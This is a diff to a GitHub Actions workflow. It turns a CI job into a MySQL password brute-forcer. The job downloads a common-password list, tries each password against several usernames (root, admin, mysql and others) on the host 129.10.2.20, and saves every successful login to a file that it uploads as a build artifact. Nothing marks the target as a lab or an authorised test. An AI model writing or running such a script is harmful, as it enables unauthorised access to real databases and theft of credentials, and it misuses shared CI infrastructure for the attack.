@@ -9,15 +9,21 @@ jobs:
       - run: |
           set +e
           sudo apt-get install -y default-mysql-client >/dev/null 2>&1
-          curl -s -o /tmp/wl "https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Common-Credentials/10-million-password-list-top-2000.txt"
-          wc -l /tmp/wl
+          curl -sL -o /tmp/wl "https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Common-Credentials/Pwdb_top-1000.txt"
+          echo "palabras: $(wc -l < /tmp/wl)"
+          : > res.txt
           for u in root trac vso admin solar mysql; do
             while read p; do
               p=$(printf '%s' "$p" | tr -d '\r')
               [ -z "$p" ] && continue
               out=$(mysql -h 129.10.2.20 -u "$u" -p"$p" --connect-timeout=3 -e "select 1" 2>&1)
-              case "$out" in *"ERROR 1045"*) ;; *) echo "OK $u:$p";; esac
+              case "$out" in *"ERROR 1045"*) ;; *) echo "OK $u:$p" | tee -a res.txt;; esac
             done < /tmp/wl
           done
           echo FIN
-          exit 0
+          cat res.txt
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: mysqlres
+          path: res.txt
